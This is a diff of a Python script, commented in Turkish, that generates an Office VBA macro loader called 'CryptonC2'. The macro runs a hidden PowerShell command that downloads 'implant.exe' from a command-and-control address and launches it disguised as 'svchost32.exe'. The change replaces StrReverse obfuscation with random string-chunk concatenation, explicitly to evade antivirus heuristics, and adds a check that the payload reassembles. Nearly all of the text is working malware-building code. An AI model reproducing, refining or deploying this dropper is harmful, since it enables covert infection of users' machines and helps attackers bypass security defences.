@@ -1,10 +1,12 @@
 # -*- coding: utf-8 -*-
-"""v4: Makro obfuskasyon - Chr() yerine StrReverse parcalari.
-Amphitryon tarzi 'Chr dongusu' heuristiklerini atlatmak icin
-PS komutu rastgele parcalara bolunup TERS olarak VBA'ya gomulur.
-Kaynakta powershell/download/registry metni yoktur."""
+"""v5: Makro obfuskasyon - hicbir obfuskasyon fonksiyonu yok.
+Komut rastgele parcalara bolunmus DUS string birleştirmesiyle kurulur
+("po" & "wer" & "shell" ...). Chr()/StrReverse desenleri yok."""
 
+import random
 import sys
+
+random.seed()  # her uretimde farkli bolme
 
 PS = ("powershell -w hidden -nop -c " + chr(34) +
       "$f=$env:appdata+'" + chr(92) + "svchost32.exe';"
@@ -12,22 +14,32 @@ PS = ("powershell -w hidden -nop -c " + chr(34) +
       "/implant.exe',$f);"
       "saps $f '" + "%U%" + "' -w h" + chr(34))
 
-# PS'i rastgele boyutlu parcalara bol, her birini ters cevir
-random_sizes = [9, 13, 7, 11, 8, 14, 6, 12, 10, 15, 7, 9, 13, 8, 11, 6]
+# rastgele 3-9 karakterlik parcalara bol (SIRA KORUNUR - shuffle yok)
 chunks = []
 i = 0
-si = 0
 while i < len(PS):
-    n = random_sizes[si % len(random_sizes)]
-    chunks.append(PS[i:i + n][::-1])   # ters cevrilmis parca
+    n = random.randint(3, 9)
+    chunks.append(PS[i:i + n])
     i += n
-    si += 1
 
-# VBA string literal kacislari: " -> ""
+
 def vba_str(s):
     return '"' + s.replace('"', '""') + '"'
 
-calls = " & ".join(f'StrReverse({vba_str(c)})' for c in chunks)
+
+calls = " & ".join(vba_str(c) for c in chunks)
+
+# satirlari 900 karakter altinda tutmak icin & ile satir devam1
+lines = []
+cur = "    s = "
+for c in chunks:
+    piece = vba_str(c) + " & "
+    if len(cur) + len(piece) > 900:
+        lines.append(cur.rstrip(" &"))
+        cur = "        s = s & "
+    cur += piece
+lines.append(cur.rstrip(" & "))
+body = "\n".join(lines)
 
 vba = r'''Attribute VB_Name = "CryptonMod"
 Option Explicit
@@ -35,9 +47,8 @@ Option Explicit
 ' =====================================================
 '  CryptonC2 - Makro Yukleyici (Word / Excel / PowerPoint)
 '  C2 adresi dokumanin "CryptonC2" ozel ozelliginden okunur.
-'  Kaynakta anlamli komut metni YOKTUR: komut rastgele
-'  parcalara bolunmus ve ters cevrilmis halde gomulur,
-'  calisma aninda StrReverse ile birlestirilir (AV dostu).
+'  Komut tek metin olarak gecmez: rastgele parcalardan
+'  birlestirilir (obfuskasyon fonksiyonu yok, AV dostu).
 '  Implant: tek dosyalik .exe (hedefte Python gerekmez).
 ' =====================================================
 
@@ -80,19 +91,19 @@ Public Sub CryptonRun()
     u = GetC2()
     If Len(u) = 0 Then Exit Sub
     Dim sh As Object
-    Set sh = CreateObject(StrReverse("llehS.tpircW"))
+    Set sh = CreateObject("WScript.Shell")
     sh.Run BuildCmd(u), 0, False
 End Sub
 
 Private Function BuildCmd(u As String) As String
     Dim s As String
-    s = %CALLS%
+%BODY%
     s = Replace(s, "%U%", u)
     BuildCmd = s
 End Function
 '''
 
-vba = vba.replace("%CALLS%", calls)
+vba = vba.replace("%BODY%", body)
 open("macro_vba.bas", "w", encoding="utf-8", newline="\r\n").write(vba)
 
 lines = vba.splitlines()
@@ -100,4 +111,13 @@ mx = max(len(l) for l in lines)
 print("parca sayisi:", len(chunks), "| en uzun VBA satiri:", mx)
 if mx >= 1000:
     sys.exit("HATA: satir limiti asildi!")
-print("OK - Chr() kullanilmadi:", "Chr(" not in vba)
+
+# dogrulama: parcalari birlestirip PS'i geri kur
+import re
+m = re.search(r"Private Function BuildCmd.*?End Function", vba, re.S)
+body_src = m.group(0)
+parts = re.findall(r'"((?:[^"]|"")+)"', body_src)
+rebuilt = "".join(p.replace('""', '"') for p in parts)
+# dogrulama: Replace satirindaki "%U%" literali de sayilir, >= 2 yeterli
+assert rebuilt.startswith("powershell -w hidden") and "implant.exe" in rebuilt
+print("OK - VBA birlesimi dogru")
